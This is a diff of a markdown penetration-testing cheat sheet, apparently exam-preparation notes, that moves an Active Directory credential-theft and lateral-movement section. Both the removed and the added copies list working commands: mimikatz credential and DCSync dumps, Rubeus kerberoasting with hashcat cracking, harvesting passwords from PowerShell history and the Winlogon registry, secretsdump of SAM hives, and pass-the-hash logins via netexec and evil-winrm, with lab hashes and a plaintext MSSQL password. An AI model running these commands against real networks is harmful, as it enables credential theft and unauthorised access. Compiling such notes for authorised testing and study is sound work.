@@ -264,51 +264,6 @@ check  wp-config.php file (/var/www/html)
 e.g. `cat wp-config.php | grep DB`
 
 
-## PE for Active Directory
-To get hash info: mimikatz tool and Rubeus.exe
-```
-powershell -ep bypass
-.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
-.\mimikatz.exe "token::elevate" "lsadump::sam" "exit"
-
-/// dcsync
-mimikatz # lsadump::dcsync /user:corp\Administrator
-mimikatz # lsadump::dcsync /user:corp\<username>
-
-/// Kerberoasting
-.\Rubeus.exe kerberoast /outfile:hashes.kerberoast
-[option] hashcat -m 13100 <hashfile> <Wordlists> -r <rule> --force
-
-```
-To get password info:  
-1.check ALL user's history info
-`cat C:\Users\Administrator (and other users)\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
-` 
-
-2. show credential info
-`cmdkey /list`
-
-3. find credential info in registry, etc
-```
-# FOR DEFAULT USER
-(Get-ItemProperty -Path "HKLM:SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name DefaultUserName -ErrorAction SilentlyContinue).DefaultUserName
-
-# FOR DEFAULT PASSWORD
-(Get-ItemProperty -Path "HKLM:SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name DefaultPassword -ErrorAction SilentlyContinue).DefaultPassword
-```
-4. we can also search SAM, SYSTEM file under windows/system32 folder
-then, crack them -→  `impacket-secretsdump -sam SAM -system SYSTEM LOCAL`
-
-THEN, Lateral movement 
-check whether credetial info are avaible for lateral movement:           
-`netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' 
-` 
-login via winrm          
-`evil-winrm  -H 4979d69d4ca66955c075c41cf45f24dc -u tom_admin  -i 10.10.167.140
-` 
- login to MSSQL server:
-`impacket-mssqlclient oscp.exam/sql_svc:Dolphin1@10.10.209.148 -windows-auth `
-  
  
 ## PE for linux standalone
 auto enum tool
@@ -451,3 +406,48 @@ then, crack them on kali -→ ` impacket-secretsdump -sam SAM -system SYSTEM LOC
 - [PE]SeManageVolumePrivilege --> use [SeManageVolumeExploit.exe](https://github.com/CsEnox/SeManageVolumeExploit/releases/download/public/SeManageVolumeExploit.exe)
 - [PE]AlwaysInstallElevated (https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation)
 
+## Lateral movement （after PE） in Active Directory
+To get hash info: mimikatz tool and Rubeus.exe
+```
+powershell -ep bypass
+.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+.\mimikatz.exe "token::elevate" "lsadump::sam" "exit"
+
+/// dcsync
+mimikatz # lsadump::dcsync /user:corp\Administrator
+mimikatz # lsadump::dcsync /user:corp\<username>
+
+/// Kerberoasting
+.\Rubeus.exe kerberoast /outfile:hashes.kerberoast
+[option] hashcat -m 13100 <hashfile> <Wordlists> -r <rule> --force
+
+```
+To get password info:  
+1.check ALL user's history info
+`cat C:\Users\Administrator (and other users)\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+` 
+
+2. show credential info
+`cmdkey /list`
+
+3. find credential info in registry, etc
+```
+# FOR DEFAULT USER
+(Get-ItemProperty -Path "HKLM:SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name DefaultUserName -ErrorAction SilentlyContinue).DefaultUserName
+
+# FOR DEFAULT PASSWORD
+(Get-ItemProperty -Path "HKLM:SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name DefaultPassword -ErrorAction SilentlyContinue).DefaultPassword
+```
+4. we can also search SAM, SYSTEM file under windows/system32 folder
+then, crack them -→  `impacket-secretsdump -sam SAM -system SYSTEM LOCAL`
+
+THEN, Lateral movement 
+check whether credetial info are avaible for lateral movement:           
+`netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' 
+` 
+login via winrm          
+`evil-winrm  -H 4979d69d4ca66955c075c41cf45f24dc -u tom_admin  -i 10.10.167.140
+` 
+ login to MSSQL server:
+`impacket-mssqlclient oscp.exam/sql_svc:Dolphin1@10.10.209.148 -windows-auth `
+  
